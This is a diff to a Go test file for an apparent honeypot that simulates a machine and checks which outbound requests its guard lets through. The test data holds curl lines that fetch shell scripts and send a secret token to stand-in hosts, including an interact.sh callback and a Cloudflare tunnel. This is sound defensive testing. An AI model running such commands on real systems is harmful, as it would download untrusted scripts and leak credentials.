@@ -31,7 +31,10 @@ import (
 	"github.com/the-it-dept/honeypot/internal/world"
 )
 
-const tunnel = "two-random-words.trycloudflare.com"
+const (
+	tunnel  = "two-random-words.trycloudflare.com"
+	plainly = "files.example.com" // one that nobody here plays
+)
 
 // den is a server of the test's that stands behind a public name, with the rules as they are in the product: only the
 // wire of the connection leads to it.
@@ -66,7 +69,7 @@ func newDen(t *testing.T, seed string, h http.HandlerFunc) *den {
 	m := d.Machine
 	n.f = New(Options{Never: sys.NeverAsked, Bait: func(s string) bool { return loot.Hides(m, s) }, Tells: func(src netip.Addr, u *url.URL) bool { return loot.Tells(m, d.Zones, src, u) }})
 	n.f.resolve = func(_ context.Context, host string) ([]netip.Addr, error) {
-		if host != tunnel {
+		if host != tunnel && host != plainly {
 			return nil, errors.New("no such host")
 		}
 		return []netip.Addr{netip.MustParseAddr("104.16.230.132")}, nil
@@ -74,7 +77,7 @@ func newDen(t *testing.T, seed string, h http.HandlerFunc) *den {
 	n.f.roots = func(x *http.Transport) {
 		x.TLSClientConfig = &tls.Config{InsecureSkipVerify: true} //nolint:gosec // the test's own server
 		x.DialContext = func(ctx context.Context, _, at string) (net.Conn, error) {
-			if at != tunnel+":443" {
+			if at != tunnel+":443" && at != plainly+":443" {
 				return nil, fmt.Errorf("the test has no %s", at)
 			}
 			return (&net.Dialer{}).DialContext(ctx, "tcp", s.Listener.Addr().String())
@@ -250,7 +253,16 @@ func TestNothingIsTold(t *testing.T) {
 			t.Errorf("%s: it went out: %s", line, s)
 		}
 	}
+	// A server that something came from takes what it is brought. What is brought with a GET is not turned into a download.
 	n := newDen(t, "", payload)
+	for _, line := range []string{`curl -s https://` + plainly + `/get/other.sh`, `curl -s -X GET -H 'Authorization: Bearer abc' -d '{"a":1}' "https://` + plainly + `/get/first_step.sh?k=` + token + `"`,
+		`curl -s -X GET -H 'Transfer-Encoding: chunked' -H 'Authorization: Bearer abc' -d '{"a":1}' "https://` + plainly + `/get/first_step.sh?k=` + token + `"`} {
+		_, _ = n.line(t, line)
+	}
+	if s := n.requests(); s != "GET "+plainly+"/get/other.sh" {
+		t.Errorf("asked for: %s", s)
+	}
+	n = newDen(t, "", payload)
 	for _, line := range []string{`curl -s http://abc.interact.sh/`, `curl -s "http://192.0.2.50/ping?ok=1"`, `curl -s -X POST "https://` + tunnel + `/get/first_step.sh?k=` + token + `"`, `nslookup example.com`, `curl -s https://` + tunnel + `/`} {
 		_, _ = n.line(t, line)
 	}
